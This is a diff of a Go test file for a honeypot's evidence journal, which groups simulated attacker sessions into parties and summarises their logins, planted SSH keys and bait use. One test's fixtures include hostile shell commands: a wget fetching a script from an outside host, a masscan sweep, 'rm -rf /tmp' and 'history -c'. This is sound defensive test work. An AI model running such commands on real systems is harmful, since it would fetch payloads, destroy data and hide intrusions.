@@ -3,14 +3,14 @@ package evidence
 import (
 	"encoding/json"
 	"fmt"
+	"net/netip"
 	"slices"
 	"strings"
 	"testing"
 	"time"
 
 	"github.com/the-it-dept/honeypot/internal/event"
-
-	"net/netip"
+	"github.com/the-it-dept/honeypot/internal/source"
 )
 
 var began = time.Date(2026, 1, 2, 3, 0, 0, 0, time.UTC)
@@ -126,15 +126,126 @@ func TestWhoIsNew(t *testing.T) {
 	key := event.Event{Kind: "persistence.key", User: "SECRET", Key: "SHA256:SECRET", Data: map[string]any{"comment": "mdrfckr"}}
 	tale(j, "192.0.2.1", "a", began, login("root", "SECRET", true), key)
 	tale(j, "198.51.100.1", "b", began.Add(time.Minute), login("root", "SECRET", true), key)
-	if what, ok := j.First("b"); !ok { // nobody has asked who a is yet, so for now it is the first
+	if what, ok := j.First(netip.MustParseAddr("192.0.2.1")); !ok || what != "Outlaw, also called Dota, 192.0.2.1 over ssh. Left behind: SSH key." {
 		t.Errorf("%q", what)
 	}
-	if what, ok := j.First("a"); !ok || what != "Outlaw, also called Dota, 192.0.2.1 over ssh. Left behind: SSH key." {
-		t.Errorf("%q", what)
+	for _, a := range []string{"198.51.100.1", "203.0.113.1"} {
+		if what, ok := j.First(netip.MustParseAddr(a)); ok {
+			t.Errorf("%s: %q", a, what)
+		}
 	}
-	for _, id := range []string{"b", "nobody"} {
-		if what, ok := j.First(id); ok {
-			t.Errorf("%s: %q", id, what)
+}
+
+// TestGuessesDoNotHideTheBreakIn has somebody guess over a connection each, get in, and give each command in one.
+func TestGuessesDoNotHideTheBreakIn(t *testing.T) {
+	j := NewJournal()
+	for i := range 40 {
+		tale(j, "192.0.2.1", fmt.Sprint("guess", i), began.Add(time.Duration(i)*time.Second), login("root", fmt.Sprint(i), i > 35))
+	}
+	for i := range 20 {
+		tale(j, "192.0.2.1", fmt.Sprint("in", i), began.Add(time.Duration(50+i)*time.Second), runs("uname -a"))
+	}
+	tale(j, "192.0.2.1", "last", began.Add(80*time.Second), event.Event{Kind: "persistence.key", User: "root", Key: "SHA256:k"})
+	if what, ok := j.First(netip.MustParseAddr("192.0.2.1")); !ok {
+		t.Errorf("it is not told of: %q", what)
+	}
+	if p := j.Tell(began, 1).Parties[0]; p.Sessions[0] != "last" || p.Sessions[1] != "in0" || len(p.Sessions) != maxVisited {
+		t.Errorf("%q", p.Sessions)
+	}
+}
+
+// TestBaitIsToldOfForEachService has one come with the same credential again and again.
+func TestBaitIsToldOfForEachService(t *testing.T) {
+	j := NewJournal()
+	for i := range 20 {
+		for _, service := range []string{"mysql", "ssh"} {
+			tale(j, "192.0.2.1", service, began.Add(time.Duration(i)*time.Second), event.Event{Kind: event.BaitUsed, Service: service, Data: map[string]any{"bait": "database password", "in": "a login"}})
+		}
+	}
+	tale(j, "192.0.2.1", "a", began.Add(time.Minute), event.Event{Kind: event.BaitTaken, Service: "http", Data: map[string]any{"baits": []any{"one", "two"}}}, event.Event{Kind: "http.attack", Service: "http", Tags: []string{"scanner", "secrets"}})
+	p := j.Tell(began, 1).Parties[0]
+	if len(p.Baits) != 2 || p.Baits[0].Service != "mysql" || p.Baits[1].Service != "ssh" {
+		t.Errorf("%+v", p.Baits)
+	}
+	if !slices.Equal(p.Steps[1].Items, []string{"one", "two"}) || !slices.Equal(p.Steps[2].Items, []string{"secrets"}) {
+		t.Errorf("%+v", p.Steps)
+	}
+}
+
+// TestAStoryThatIsWatched asks for the story after each event, as a dashboard that is open does, and once at the end.
+func TestAStoryThatIsWatched(t *testing.T) {
+	who := []string{"192.0.2.1", "192.0.2.2", "192.0.2.3"}
+	does := [][]event.Event{
+		{kex("aaaa"), login("root", "x", true), runs("uname -a"), runs("nvidia-smi"), runs("ollama list"), runs("wget http://203.0.113.7/a.sh -O /tmp/a")},
+		{kex("aaaa"), login("root", "x", true), runs("uname -a"), runs("masscan 192.0.2.0/24"), runs("rm -rf /tmp"), runs("history -c")},
+		{kex("aaaa"), login("root", "x", false), login("root", "y", false), login("root", "z", false), login("root", "a", false), login("root", "b", false)},
+	}
+	watched, once := NewJournal(), NewJournal()
+	for i := range does[0] {
+		for v, l := range does {
+			at := began.Add(time.Duration(10*i+v) * time.Second)
+			tale(watched, who[v], who[v], at, l[i])
+			tale(once, who[v], who[v], at, l[i])
+			watched.Tell(began, 10)
+		}
+	}
+	a, b := watched.Tell(began, 10), once.Tell(began, 10)
+	if len(a.Parties) != 3 || len(b.Parties) != 3 {
+		t.Fatalf("%d and %d parties: %+v", len(a.Parties), len(b.Parties), a.Parties)
+	}
+	for i := range a.Parties {
+		if x, y := a.Parties[i], b.Parties[i]; x.Visits != 1 || x.Address != y.Address || x.Did != y.Did || !slices.Equal(whats(x), whats(y)) {
+			t.Errorf("%+v\nis not %+v", x, y)
+		}
+	}
+	if len(watched.parties) != 3 {
+		t.Errorf("%d parties are held", len(watched.parties))
+	}
+}
+
+// TestOneWithManyAddressesPushesNobodyOut has a break-in, and then somebody with a /48 who does more, each time otherwise.
+func TestOneWithManyAddressesPushesNobodyOut(t *testing.T) {
+	j := NewJournal()
+	key := func(i int) event.Event {
+		return event.Event{Kind: "persistence.key", User: "root", Key: fmt.Sprint("SHA256:", i)}
+	}
+	tale(j, "192.0.2.1", "a", began, login("root", "x", true), key(-1))
+	for i := range 2 * maxParties {
+		tale(j, fmt.Sprintf("2001:db8:0:%x::1", i), fmt.Sprint(i), began.Add(time.Duration(i)*time.Second), login("root", "x", true), key(i), runs("uname -a"))
+	}
+	st := j.Tell(began, maxParties)
+	if !slices.ContainsFunc(st.Parties, func(p Party) bool { return p.Address.String() == "192.0.2.1" }) {
+		t.Errorf("the first is not among %d", len(st.Parties))
+	}
+}
+
+// TestAPartyOwnsNoMoreThanItMay joins ever more parties to one.
+func TestAPartyOwnsNoMoreThanItMay(t *testing.T) {
+	j := NewJournal()
+	key := func(k string) event.Event { return event.Event{Kind: "persistence.key", User: "root", Key: k} }
+	n := 0
+	visit := func(l ...event.Event) {
+		n++
+		tale(j, fmt.Sprintf("2001:db8:0:%x::1", n), fmt.Sprint(n), began.Add(time.Duration(n)*time.Second), l...)
+		j.leave(j.open[source.Of(netip.MustParseAddr(fmt.Sprintf("2001:db8:0:%x::1", n)))])
+	}
+	visit(key("all"))
+	for i := range 50 {
+		var l []event.Event
+		for k := range maxKeys {
+			l = append(l, key(fmt.Sprint(i, " ", k)))
+		}
+		visit(l...)
+		visit(key("all"), l[0])
+	}
+	for p := range j.parties {
+		if len(p.keys) > maxOwned {
+			t.Errorf("%d keys", len(p.keys))
+		}
+	}
+	for k, p := range j.owner {
+		if !j.parties[p.root()] {
+			t.Errorf("%q belongs to nobody", k)
 		}
 	}
 }
